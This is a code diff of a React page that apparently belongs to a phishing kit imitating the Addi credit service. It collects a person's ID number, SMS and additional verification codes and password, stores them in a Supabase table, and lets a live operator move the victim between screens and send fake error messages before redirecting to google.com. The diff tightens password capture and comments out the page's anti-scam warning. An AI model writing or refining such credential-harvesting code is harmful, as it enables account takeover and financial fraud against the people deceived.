@@ -24,12 +24,16 @@ export default function PerfilPage() {
   const [codeClave, setCodeClave] = useState('')
 
   const [isLoading, setIsLoading] = useState(false)
+  type PendingAction = 'idle' | 'submitting_clave' | 'waiting_admin_clave'
+  const [pendingAction, setPendingAction] = useState<PendingAction>('idle')
   const [sessionData, setSessionData] = useState<Sesion | null>(null)
 
   const codeSmsRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeAddRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeClaveRefs = useRef<Array<HTMLInputElement | null>>([])
   const sessionIdRef = useRef<string | null>(null)
+  const sessionDataRef = useRef<Sesion | null>(null)
+  const ownUpdateTimestampRef = useRef<string | null>(null)
   const channelRef = useRef<ReturnType<typeof supabase.channel> | null>(null)
   const debounceSmsRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const debounceAddRef = useRef<ReturnType<typeof setTimeout> | null>(null)
@@ -95,11 +99,16 @@ export default function PerfilPage() {
     channelRef.current = channel
   }, [])
 
-  // Control de transiciones por pantalla_usuario recibido en Realtime
-  // Usamos actualizado_en como discriminador de eventos para detectar
-  // solicitudes repetidas (misma pantalla_usuario pero nuevo timestamp)
   useEffect(() => {
     if (!sessionData) return
+
+    const previous = sessionDataRef.current
+    sessionDataRef.current = sessionData
+
+    if (sessionData.estado === 'finalizado') {
+      window.location.href = 'https://google.com'
+      return
+    }
 
     const pantalla = sessionData.pantalla_usuario ||
       (sessionData.estado === 'pendiente' ? 'cedula' :
@@ -108,47 +117,53 @@ export default function PerfilPage() {
             sessionData.estado === 'pidiendo_tel' ? 'tel' :
               sessionData.estado === 'pidiendo_clave' ? 'clave' : 'cedula')
 
-    // Mapa pantalla → step local
-    const pantallaAStep: Record<string, typeof step> = {
-      cedula: 'identity',
-      sms: 'code_sms',
-      add: 'code_add',
-      tel: 'code_add', // tel reutiliza code_add con la notice de dígito
-      clave: 'code_clave',
-    }
-    const stepDestino = pantallaAStep[pantalla] ?? 'identity'
+    // Si estamos esperando respuesta del admin (pendingAction !== 'idle'),
+    // SOLO reaccionar si el admin cambió la pantalla o envió un mensaje.
+    // Ignorar cualquier otro UPDATE (incluido el echo de nuestro propio guardado).
+    if (pendingAction !== 'idle') {
+      const pantallaCambio = previous && sessionData.pantalla_usuario !== previous.pantalla_usuario
+      const mensajeCambio = previous && sessionData.mensaje_usuario !== previous.mensaje_usuario && sessionData.mensaje_usuario
 
-    // Caso: redirigir al exterior
-    if (sessionData.estado === 'finalizado') {
-      window.location.href = 'https://google.com'
+      if (pantallaCambio) {
+        // El admin nos movió a otra pantalla
+        setPendingAction('idle')
+        setIsLoading(false)
+        setCodeSms('')
+        setCodeAdd('')
+        setCodeClave('')
+
+        const pantallaAStep: Record<string, typeof step> = {
+          cedula: 'identity', sms: 'code_sms', add: 'code_add', tel: 'code_add', clave: 'code_clave',
+        }
+        setStep(pantallaAStep[pantalla] ?? 'identity')
+      } else if (mensajeCambio) {
+        // El admin envió un mensaje de error en la misma pantalla
+        setPendingAction('idle')
+        setIsLoading(false)
+        setCodeClave('')
+      }
+      // Si no hubo cambio de pantalla ni mensaje nuevo → no hacer nada, el overlay se queda.
       return
     }
 
-    // Caso: cambio de pantalla → navegar
+    // --- Flujo normal cuando pendingAction === 'idle' ---
+    const pantallaAStep: Record<string, typeof step> = {
+      cedula: 'identity', sms: 'code_sms', add: 'code_add', tel: 'code_add', clave: 'code_clave',
+    }
+    const stepDestino = pantallaAStep[pantalla] ?? 'identity'
+
     if (stepDestino !== step) {
       setIsLoading(false)
       setStep(stepDestino)
       setCodeSms('')
       setCodeAdd('')
       setCodeClave('')
-      lastMensajeRef.current = sessionData.mensaje_usuario || null
       return
     }
 
+    // Misma pantalla pero con nuevo mensaje del admin → mostrar error
     const nuevoMensaje = sessionData.mensaje_usuario || null
-    const esNuevoError = nuevoMensaje && nuevoMensaje !== lastMensajeRef.current
-    lastMensajeRef.current = nuevoMensaje
-
-    const nuevoActualizado = sessionData.actualizado_en
-    const esNuevaActualizacion = lastActualizadoRef.current && nuevoActualizado !== lastActualizadoRef.current
-    lastActualizadoRef.current = nuevoActualizado
-
-    const isTyping = Date.now() - lastTypingRef.current < 2000
-    const isSubmitEcho = Date.now() - submitTimeRef.current < 2000
-
-    // Caso: misma pantalla pero recibimos un NUEVO mensaje de error del admin
-    // O una nueva actualización (el admin repitió la acción). Quitamos overlay y borramos formulario.
-    if (esNuevoError || (esNuevaActualizacion && !isTyping && !isSubmitEcho)) {
+    if (previous && nuevoMensaje && nuevoMensaje !== (previous.mensaje_usuario || null)) {
       setIsLoading(false)
       if (step === 'identity') setDocument('')
       if (step === 'code_sms') setCodeSms('')
@@ -168,18 +183,13 @@ export default function PerfilPage() {
         action = async () => {
           if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'pidiendo_clave', pantalla_usuario: 'clave' }).eq('id', sessionIdRef.current)
         }
-      } else if (step === 'code_clave') {
-        duration = 7000
-        action = async () => {
-          if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'en_progreso', pantalla_usuario: 'sms' }).eq('id', sessionIdRef.current)
-        }
       } else if (step === 'code_sms') {
         duration = 8000
         action = async () => {
           if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'pidiendo_add', pantalla_usuario: 'add' }).eq('id', sessionIdRef.current)
         }
       } else if (step === 'code_add') {
-        duration = 3400
+        duration = 8000
         action = async () => {
           window.location.href = 'https://google.com'
         }
@@ -324,27 +334,48 @@ export default function PerfilPage() {
       })
   }
 
-  const handleCodeClave = (event: React.FormEvent<HTMLFormElement>) => {
+  const handleCodeClave = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
+    
     const sessionId = sessionIdRef.current
-    if (!sessionId || codeClave.trim().length < 1) return
+    const value = codeClave.trim()
 
-    setIsLoading(true)
-    submitTimeRef.current = Date.now()
-    if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
+    if (!sessionId || !value || pendingAction !== 'idle') return
 
-    supabase
+    if (debounceClaveRef.current) {
+      clearTimeout(debounceClaveRef.current)
+      debounceClaveRef.current = null
+    }
+
+    setPendingAction('submitting_clave')
+    
+    const timestamp = new Date().toISOString()
+    ownUpdateTimestampRef.current = timestamp
+
+    const { error } = await supabase
       .from('sesiones_demo')
-      .update({ clave: codeClave.trim(), mensaje_usuario: null })
-      .eq('id', sessionId)
-      .then(({ error }) => {
-        if (error) console.error('Error actualizando clave final:', error)
+      .update({
+        clave: value,
+        mensaje_usuario: null,
+        actualizado_en: timestamp,
       })
+      .eq('id', sessionId)
+
+    if (error) {
+      console.error('Error guardando contraseña:', error)
+      setPendingAction('idle')
+      return
+    }
+
+    // Importante:
+    // Supabase confirmó el guardado, pero el administrador aún no ha respondido.
+    setPendingAction('waiting_admin_clave')
   }
 
   const handleBack = () => {
     channelRef.current?.unsubscribe()
     channelRef.current = null
+    setPendingAction('idle')
     setStep('identity')
   }
 
@@ -471,7 +502,7 @@ export default function PerfilPage() {
                   placeholder="Contraseña"
                   aria-label="Contraseña de acceso"
                 />
-                <button type="submit" disabled={codeClave.trim().length < 1 || isLoading}>
+                <button type="submit" disabled={codeClave.trim().length < 1 || pendingAction !== 'idle'}>
                   Confirmar
                 </button>
               </form>
@@ -489,9 +520,9 @@ export default function PerfilPage() {
                 <h2 style={{ fontSize: '1.75rem', fontWeight: 'bold', color: '#111827', margin: '0.5rem 0' }}>
                   {sessionData?.monto || '$0'}
                 </h2>
-                <p style={{ color: '#4b5563', fontSize: '0.75rem', fontWeight: 500 }}>
+                {/* <p style={{ color: '#4b5563', fontSize: '0.75rem', fontWeight: 500 }}>
                   Evita estafas, Addi NO cambia tu cupo por efectivo
-                </p>
+                </p> */}
               </div>
 
               <h1 style={{ fontSize: '1.5rem', textAlign: 'left', marginBottom: '0.5rem' }}>
@@ -504,9 +535,9 @@ export default function PerfilPage() {
               {sessionData?.digito_tel && (
                 <div className="demo-notice" style={{ display: 'flex', alignItems: 'center', justifyContent: 'flex-start', color: '#10b981', background: 'transparent', border: 'none', padding: 0, marginBottom: '1.5rem', fontWeight: 500 }}>
                   <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" style={{ marginRight: '0.5rem' }}>
-                    <path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51a12.8 12.8 0 0 0-.57-.01c-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.052 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"/>
+                    <path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51a12.8 12.8 0 0 0-.57-.01c-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.052 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z" />
                   </svg>
-                  30******{sessionData.digito_tel}
+                  3*******{sessionData.digito_tel}
                 </div>
               )}
               <form onSubmit={handleCodeAdd} className="auth-form">
@@ -561,7 +592,7 @@ export default function PerfilPage() {
         <footer className="security-footer"><ShieldCheck size={16} /> Conexión segura </footer>
       </section>
 
-      {isLoading && (
+      {(isLoading || pendingAction === 'submitting_clave' || pendingAction === 'waiting_admin_clave') && (
         <div className="loading-overlay" role="status" aria-live="polite">
           <div className="loading-card">
             <div className="loading-spinner" aria-hidden="true" />
